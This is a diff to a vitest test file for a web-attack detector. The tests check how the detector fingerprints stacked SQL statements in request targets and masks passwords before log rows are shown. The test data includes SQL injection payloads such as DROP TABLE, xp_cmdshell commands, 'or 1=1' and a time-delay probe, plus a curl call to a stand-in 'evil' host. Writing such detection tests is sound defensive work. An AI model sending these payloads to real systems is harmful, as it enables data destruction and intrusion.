@@ -1,4 +1,5 @@
 import { describe, it, expect } from "vitest";
+import { maskForCut } from "../../src/analysis/cutMasked.js";
 import {
   decodeRequestTarget,
   escapeControlChars,
@@ -198,6 +199,68 @@ describe("webAttackSignal", () => {
     expect(digest("/x?id=1';ALTER TABLE users RENAME COLUMN a TO c;--&_=1")).not.toBe(rename);
   });
 
+  describe("a stacked DROP, INSERT, UPDATE, DELETE or EXEC keeps its statement (#4217)", () => {
+    const digest = (target: string) =>
+      inspectRequestFields({ target, referer: "", ua: "" }).inspection?.digest;
+    const shown = (target: string) => webAttackSignal(target)?.matches[0].excerpt ?? "";
+    // The row as an importer writes it, masked the way it is for the AI.
+    const maskedRow = (target: string) =>
+      maskForCut(`[match: "${shown(target)}"] GET /page (host shop.example.test) (ua 'probe')`);
+
+    it.each([
+      ["DROP TABLE users", "DROP TABLE orders"],
+      ["UPDATE users SET a=1", "UPDATE uploads SET a=1"],
+      ["DELETE FROM users", "DELETE FROM orders"],
+      ["INSERT INTO users VALUES (1)", "INSERT INTO admins VALUES (1)"],
+      ["EXEC xp_cmdshell 'whoami'", "EXEC xp_cmdshell 'ipconfig /all'"],
+      ["UPDATE users SET k='a-1'", "UPDATE users SET k='a-2'"],
+    ])("two statements are two identities: %s | %s", (one, two) => {
+      const first = digest(`/x?id=1;${one}`);
+      expect(first).toMatch(/^[0-9a-f]{16}$/);
+      expect(digest(`/x?id=1;${two}`)).not.toBe(first);
+      expect(shown(`/x?id=1;${one}`)).toBe(`;${one}`);
+    });
+
+    it.each(["DROP TABLE users", "ALTER TABLE users ADD c int"])(
+      "padding around the statement is no new identity: %s",
+      (statement) => {
+        const first = digest(`/x?id=1;${statement}`);
+        expect(digest(`/x?id=1;${statement}&_=1`)).toBe(first);
+        expect(digest(`/x?id=1;${statement}&_=2`)).toBe(first);
+        expect(digest(`/x?id=1;${statement}-- aaaa`)).toBe(first);
+        expect(digest(`/x?id=1;${statement}-- bbbb`)).toBe(first);
+        expect(digest(`/x?pad=zzz&id=77771;${statement}`)).toBe(first);
+      },
+    );
+
+    it.each([
+      ["a value longer than the shown match", `password='${"Zq7".repeat(20)}'`],
+      ["a value that opens at the end of the shown match", `nickname='abcdefghijkl', k='x', password='Zq7'`],
+      ["a value the request itself closes", "password='Zq7Zq7"],
+      ["a value that holds a separator", "password='Zq7Zq7;Zq7'"],
+      ["a value that holds two hyphens", "password='Zq7Zq7--Zq7'"],
+    ])("masking hides the password and not the rest of the row: %s", (_what, set) => {
+      const target = `/x?id=1;UPDATE users SET ${set}`;
+      expect(shown(target).length).toBeLessThanOrEqual(60);
+      const row = maskedRow(target);
+      expect(row).not.toContain("Zq7");
+      expect(row).toContain("] GET /page (host shop.example.test) (ua 'probe')");
+    });
+
+    it("never opens a quote of its own, wherever the shown match is cut", () => {
+      for (let pad = 1; pad <= 60; pad++) {
+        const text = shown(`/x?id=1;UPDATE users SET ${"n".repeat(pad)}='abcdef', b='c'`);
+        expect(text.length, text).toBeLessThanOrEqual(60);
+        expect(text.split("'").length % 2, text).toBe(1);
+      }
+    });
+
+    it("the shown match of the other rules is as it was", () => {
+      expect(shown("/x?id=1; waitfor delay '0:0:5'")).toBe("; waitfor delay '");
+      expect(shown("/x?id=1' or 1=1--")).toBe("' or 1=1");
+    });
+  });
+
   it("returns the full match for identity and a bounded, escaped excerpt for display", () => {
     const long = `/x?q=;curl http://evil/${"a".repeat(200)}`;
     const r = webAttackSignal(long)!;
@@ -227,6 +290,8 @@ describe("webAttackSignal", () => {
       "1;grant all ".repeat(MAX_FIELD / 12),
       `1;grant ${"a_".repeat(MAX_FIELD / 2 - 8)}`,
       `1;${" ".repeat(MAX_FIELD - 2)}`,
+      "1;drop a-".repeat(MAX_FIELD / 9),
+      ";update a".repeat(MAX_FIELD / 9),
       "=".repeat(MAX_FIELD),
     ];
     for (const shape of shapes) {
